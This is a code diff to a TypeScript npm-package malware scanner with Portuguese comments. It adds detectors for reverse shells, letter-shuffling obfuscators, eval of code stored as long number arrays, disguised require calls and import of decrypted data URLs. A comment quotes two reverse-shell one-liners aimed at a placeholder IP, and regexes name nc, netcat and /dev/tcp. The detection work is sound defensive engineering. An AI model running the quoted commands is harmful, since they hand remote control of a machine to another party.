@@ -3,6 +3,7 @@ import * as walk from "acorn-walk";
 import type { Finding } from "./types.js";
 import type { SourceFile } from "./tarball.js";
 import { createHash } from "node:crypto";
+import { isBuiltin } from "node:module";
 import { lang, t } from "./i18n.js";
 import { Names } from "./resolve.js";
 
@@ -142,6 +143,21 @@ const isPipeToShell = (s: string) => (/\b(curl|wget)\b/i.test(s) && /\|\s*(sudo\
   (/\bpowershell\b/i.test(s) && /-enc\b|DownloadString|Invoke-WebRequest|\b(iwr|iex)\b/i.test(s));
 /** Um trecho de código depois de 150 espaços na mesma linha: fica fora da tela no editor e no diff do GitHub. */
 const HIDDEN_GAP = /\S[ \t]{150,}\S/;
+/**
+ * Shell reverso: um shell ligado a uma conexão de rede, que dá a quem está do outro lado o controle da máquina.
+ * `bash -i >& /dev/tcp/1.2.3.4/9999 0>&1` e `nc -e /bin/sh 1.2.3.4 9999`. Nenhum dos 3.000 pacotes mais baixados cita um.
+ */
+export const REVERSE_SHELL = /[<>]&?\s*\/dev\/(tcp|udp)\/|\b(nc|ncat|netcat)(\.traditional)?\s(?:[^\n|;&]{0,80}\s)?-(e|c)\s*['"]?(\/(usr\/)?bin\/|(ba|z)?sh\b|cmd\b)/;
+const SHELL_PROGRAM = /^(\/(usr\/)?bin\/)?(ba|z|da|k)?sh$|^(cmd|powershell|pwsh)(\.exe)?$/i;
+/**
+ * O embaralhador que esconde o nome `constructor` (e, com ele, o `Function`) trocando letras de lugar com contas:
+ * `h=p*(a+528)+(p%31420)`, e a mesma conta de novo com outros números. É o mesmo gerador em várias campanhas de 2025 e 2026.
+ */
+const SHUFFLER = /=\s*([\w$]+)\s*\*\s*\(\s*[\w$]+\s*\+\s*\d{2,4}\s*\)\s*\+\s*\(\s*\1\s*%\s*\d{4,6}\s*\)[;,]\s*(?:var\s+)?[\w$]+\s*=\s*\1\s*\*\s*\(\s*[\w$]+\s*\+\s*\d{2,4}\s*\)\s*\+\s*\(\s*\1\s*%\s*\d{4,6}\s*\)/;
+/** Nome de um pacote do npm, sem subpasta. */
+const PACKAGE_NAME = /^(@[a-z0-9][\w.-]*\/)?[a-z0-9][\w.-]*$/;
+/** Quantos números seguidos dentro de um eval já são código escrito como lista (`[40,99,117,…].map(…)`). */
+const NUMERIC_CODE = 200;
 const EXEC_FNS = /^(exec|execSync|execFile|execFileSync|spawn|spawnSync|execa|execaSync|execaCommand|execaCommandSync)$/;
 const PKG_MANAGERS = /(^|[\/\\])(npm|pnpm|yarn|bun)(\.cmd|\.exe)?$/;
 /** `npm install <pacote>`, com o nome escrito no código (o esbuild e o swc instalam a própria versão, com o nome montado na hora). */
@@ -159,6 +175,7 @@ const STRING_RULES: [rule: string, test: (s: string) => boolean, max: number][] 
   ["github-backdoor", (s) => GITHUB_BACKDOOR.test(s) && !API_ROUTE.test(s), 2000], ["secret-scanner", (s) => SECRET_SCANNER.test(s), 2000],
   ["disguised-url", isDisguisedUrl, 2000],
   ["exfil-endpoint", (s) => EXFIL_ENDPOINT.test(s), 2000], ["pipe-to-shell", isPipeToShell, 2000],
+  ["reverse-shell", (s) => REVERSE_SHELL.test(s), 2000],
 ];
 const stringRules = (s: string) => STRING_RULES.filter(([, test, max]) => s.length < max && test(s)).map(([rule]) => rule);
 
@@ -250,6 +267,8 @@ function lineAt(s: string, index: number): number {
   return line;
 }
 
+const SHUFFLED = () => t("Function montado com letras embaralhadas", "Function assembled from shuffled letters");
+
 function textFindings(file: SourceFile): Finding[] {
   const out: Finding[] = [];
   const s = file.content;
@@ -260,6 +279,8 @@ function textFindings(file: SourceFile): Finding[] {
   const obf = s.search(/(?<![\w$])_0x[0-9a-f]{4,}(?![\w$])/i);
   if (obf !== -1) add("obfuscation", obf, t("identificadores _0x… (arquivo não parseável)", "_0x… identifiers (unparseable file)"));
   else if (OBFUSCATOR_ALPHABET.test(s)) add("obfuscation", s.search(OBFUSCATOR_ALPHABET), t("decodificador do obfuscator.io", "obfuscator.io decoder"));
+  const shuffler = s.search(SHUFFLER);
+  if (shuffler !== -1) for (const rule of ["obfuscation", "eval"]) add(rule, shuffler, SHUFFLED());
   for (const [rule, re] of TEXT_RULES) {
     const at = s.search(re);
     if (at !== -1) add(rule, at, asText);
@@ -477,6 +498,7 @@ export function analyzeFile(file: SourceFile): Finding[] {
   // Um endereço por criptomoeda e por arquivo basta: bibliotecas de web3 têm centenas de endereços de contrato.
   const chains = new Set<string>();
   const checkString = (s: string, node: acorn.Node) => {
+    if (/^data:(text|application)\/javascript\b/i.test(s)) jsDataUrl = true;
     for (const rule of stringRules(s)) add(rule, node, s.slice(0, 80));
     const chain = s.length <= 90 ? cryptoAddress(s) : null;
     if (chain && !chains.has(chain)) { chains.add(chain); add("crypto-address", node, `${chain}: ${s}`); }
@@ -543,6 +565,28 @@ export function analyzeFile(file: SourceFile): Finding[] {
     // CryptoJS.AES.decrypt(…): o mesmo que o createDecipheriv, numa biblioteca muito usada por malware.
     else if (fn === "decrypt" && node.callee.type === "MemberExpression" && /^(AES|DES|TripleDES|RC4|RC4Drop|Rabbit|RabbitLegacy|Blowfish)$/.test(names.calleeName(node.callee.object as acorn.AnyNode) ?? "")) add("base64-decode", node, "CryptoJS");
   };
+  /** O código executado (`eval(…)`) sai de uma lista de números escrita ali: o worm do binding.gyp (2026) guarda 4 MB assim. */
+  const numericCode = (args: readonly acorn.AnyNode[]) => {
+    for (const a of args) {
+      let found: acorn.Node | undefined;
+      const look = (n: acorn.Node) => walk.simple(n, { ArrayExpression(x) {
+        const list = (x as acorn.ArrayExpression).elements;
+        if (list.length >= NUMERIC_CODE && list.every((e) => e?.type === "Literal" && typeof e.value === "number")) found ??= x;
+      } });
+      look(names.origin(a));
+      if (found) return void add("base64-decode", found, t(`código escrito como lista de ${(found as acorn.ArrayExpression).elements.length} números`, `code written as a list of ${(found as acorn.ArrayExpression).elements.length} numbers`));
+    }
+  };
+  /** `module['require']("x")`, ou o nome do pacote montado em pedaços: só serve para a dependência não aparecer numa busca. */
+  const disguisedRequire = (node: acorn.Node, arg: acorn.AnyNode | undefined) => {
+    const from = arg && names.origin(arg);
+    if (from?.type !== "CallExpression" && from?.type !== "BinaryExpression") return;
+    const name = names.string(arg);
+    if (name && PACKAGE_NAME.test(name) && !isBuiltin(name)) add("disguised-require", node, name);
+  };
+  let shellSpawned: acorn.Node | undefined, pipedToStdin = false, decrypts = false, jsDataUrl = false, dynamicImport: acorn.Node | undefined;
+  const shuffler = file.content.search(SHUFFLER);
+  if (shuffler !== -1) for (const rule of ["obfuscation", "eval"]) findings.push({ rule, file: file.path, line: lineAt(file.content, shuffler), detail: SHUFFLED() });
   const invisible = INVISIBLE_RUN.exec(file.content);
   if (invisible) findings.push({ rule: "invisible-code", file: file.path, line: lineAt(file.content, invisible.index),
     detail: t(`${[...invisible[0]].length} caracteres invisíveis seguidos`, `${[...invisible[0]].length} invisible characters in a row`) });
@@ -593,6 +637,18 @@ export function analyzeFile(file: SourceFile): Finding[] {
           if (names.isGlobalRef(callee, "eval")) add("eval", node);
           if (names.isGlobalRef(callee, "Function")) add("eval", node, "Function()");
           if (names.isFunctionCtor(callee)) add("eval", node, "Function() via .constructor");
+          if (names.isGlobalRef(callee, "eval") || names.isGlobalRef(callee, "Function")) numericCode(node.arguments as acorn.AnyNode[]);
+          if (callee.type === "MemberExpression" && callee.computed && callee.object.type === "Identifier" && callee.object.name === "module" && names.propName(callee) === "require")
+            add("disguised-require", node, names.string(node.arguments[0]) ?? "module['require']");
+          else if (names.isLoader(callee)) disguisedRequire(node, node.arguments[0] as acorn.AnyNode);
+          {
+            const list = node.arguments[1];
+            if (/^spawn(Sync)?$/.test(names.calleeName(callee) ?? "") && SHELL_PROGRAM.test(names.string(node.arguments[0]) ?? "") &&
+                (list?.type !== "ArrayExpression" || list.elements.every((e) => names.string(e as acorn.AnyNode) === "-i"))) shellSpawned ??= node;
+            const to = node.arguments[0];
+            if (names.calleeName(callee) === "pipe" && to?.type === "MemberExpression" && names.propName(to) === "stdin") pipedToStdin = true;
+            if (/^(decrypt|createDecipher(iv)?)$/.test(names.calleeName(callee) ?? "")) decrypts = true;
+          }
           codeRun(node);
           fileUse(node);
           // fetch(u).then((r) => r.text()).then(eval): o eval vai como valor, e quem o chama é o then.
@@ -624,6 +680,8 @@ export function analyzeFile(file: SourceFile): Finding[] {
         }
         case "ImportExpression": // import("child_process")
           loads(node.source as acorn.AnyNode);
+          disguisedRequire(node, node.source as acorn.AnyNode);
+          if (names.string(node.source) === null) dynamicImport ??= node;
           for (const m of watched(names.strings(node.source))) {
             checkModule(m, node);
             // import("data:text/javascript;base64,…"): o módulo é o próprio texto.
@@ -647,7 +705,7 @@ export function analyzeFile(file: SourceFile): Finding[] {
           break;
         case "NewExpression":
           endpoint(node, requestHost(names, node));
-          if (names.isGlobalRef(node.callee, "Function")) add("eval", node, "new Function()");
+          if (names.isGlobalRef(node.callee, "Function")) { add("eval", node, "new Function()"); numericCode(node.arguments as acorn.AnyNode[]); }
           if (names.isFunctionCtor(node.callee)) add("eval", node, "new Function() via .constructor");
           codeRun(node);
           if (node.callee.type === "MemberExpression" && names.propName(node.callee) === "Script") add("code-load", node, "new vm.Script()");
@@ -739,6 +797,9 @@ export function analyzeFile(file: SourceFile): Finding[] {
   }
 
   if (stackFn && stackFns >= 5) add("obfuscation", stackFn, t("funções reescritas pelo js-confuser", "functions rewritten by js-confuser"));
+  if (shellSpawned && pipedToStdin && findings.some((f) => f.rule === "network")) add("reverse-shell", shellSpawned, t("shell ligado a uma conexão de rede", "shell wired to a network connection"));
+  // Decifra um texto, faz dele um endereço `data:text/javascript` e o importa: é um eval sem a palavra eval.
+  if (decrypts && jsDataUrl && dynamicImport) for (const rule of ["eval", "base64-decode"]) add(rule, dynamicImport, t("import() de código decifrado", "import() of decrypted code"));
   if (inspector && evaluates) add("eval", evaluates, "inspector: Runtime.evaluate");
   // Decodifica, grava num arquivo e carrega ou executa esse mesmo arquivo.
   if (nodeStdin && stdinFed) add("eval", nodeStdin, t("código entregue ao node pela entrada padrão", "code handed to node through standard input"));
